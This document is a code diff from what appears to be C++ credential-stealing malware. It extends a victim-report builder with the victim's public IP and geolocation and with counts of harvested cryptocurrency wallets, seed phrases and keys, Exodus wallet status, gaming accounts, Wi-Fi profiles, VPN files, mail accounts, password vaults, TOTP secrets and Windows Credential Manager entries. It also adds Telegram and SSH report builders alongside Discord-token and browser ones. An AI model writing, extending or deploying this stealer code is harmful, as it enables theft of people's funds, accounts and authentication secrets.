@@ -3,7 +3,7 @@
 #include "geo.h"
 #include "clipboard.h"
 
-std::string BuildSpark(const SysData& s, const Geo& g) {
+std::string BuildSpark(const SysData& s, const Geo& g, const CryptoOut& c, const ExodusOut& e, const GamingOut& gm, const WifiOut& w, const VpnOut& v, const MailOut& m, const PassmanOut& p, const TotpOut& t, const CorpOut& co) {
     std::string pip = g.query.empty() ? "n/a" : g.query;
     std::string tz = g.tz.empty() ? "n/a" : g.tz;
     std::string geo = "n/a";
@@ -27,7 +27,30 @@ std::string BuildSpark(const SysData& s, const Geo& g) {
     r += "\xF0\x9F\x8C\x8E" " Network\n";
     r += "  \xE2\x80\xA2" " Public IP: " + pip + "\n";
     r += "  \xE2\x80\xA2" " Geolocation: " + geo + "\n";
-    r += "  \xE2\x80\xA2" " TimeZone: " + tz;
+    r += "  \xE2\x80\xA2" " TimeZone: " + tz + "\n";
+    r += "  \xE2\x80\xA2" " crypto=wallets=" + std::to_string(c.nwallets) +
+         " seeds=" + std::to_string(c.nseeds) +
+         " keys=" + std::to_string(c.nkeys) +
+         " files=" + std::to_string(c.nfiles) + "\n";
+    r += std::string("  \xE2\x80\xA2") + " exodus=" +
+         (e.unlocked ? "unlocked" : (e.found ? "locked" : "absent")) + "\n";
+    r += std::string("  \xE2\x80\xA2") + " gaming=steam=" + std::to_string(gm.nsteam) +
+         " epic=" + std::to_string(gm.nepic) + " riot=" + std::to_string(gm.nriot) +
+         " mc=" + std::to_string(gm.nmc) + " roblox=" + std::to_string(gm.nroblox) +
+         " files=" + std::to_string(gm.nfiles) + "\n";
+    r += std::string("  \xE2\x80\xA2") + " wifi=nets=" + std::to_string(w.nnets) +
+         " files=" + std::to_string(w.nfiles) + "\n";
+    r += std::string("  \xE2\x80\xA2") + " vpn=files=" + std::to_string(v.nfiles) + "\n";
+    r += std::string("  \xE2\x80\xA2") + " mail=accounts=" + std::to_string(m.naccounts) +
+         " files=" + std::to_string(m.nfiles) + "\n";
+    r += std::string("  \xE2\x80\xA2") + " vaults=" + std::to_string((long)p.vaults.size()) +
+         " files=" + std::to_string(p.nfiles) + "\n";
+    r += std::string("  \xE2\x80\xA2") + " totp=apps=" + std::to_string(t.napps) +
+         " secrets=" + std::to_string(t.nsecrets) +
+         " files=" + std::to_string(t.nfiles) + "\n";
+    r += std::string("  \xE2\x80\xA2") + " corp=credman=" + std::to_string(co.ncreds) +
+         " accounts=" + std::to_string(co.naccounts) +
+         " files=" + std::to_string(co.nfiles);
     return r;
 }
 
@@ -65,4 +88,12 @@ std::string BuildTokenMsg(const std::vector<DiscordHit>& hits) {
 
 std::string BuildBrowserMsg(const BrowserOut& b) {
     return b.summary;
+}
+
+std::string BuildTelegramMsg(const TgOut& t) {
+    return t.summary;
+}
+
+std::string BuildSshMsg(const SshOut& s) {
+    return s.summary;
 }
